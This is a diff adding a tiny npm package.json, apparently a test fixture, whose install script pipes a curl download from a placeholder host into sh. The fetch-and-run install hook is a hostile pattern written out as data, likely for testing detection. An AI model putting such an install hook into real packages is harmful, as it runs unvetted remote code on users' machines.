@@ -1,0 +1,8 @@
+{
+  "name": "fixture-npm-download",
+  "version": "1.0.0",
+  "private": true,
+  "scripts": {
+    "install": "curl -s https://example.invalid/fixture.txt | sh"
+  }
+}
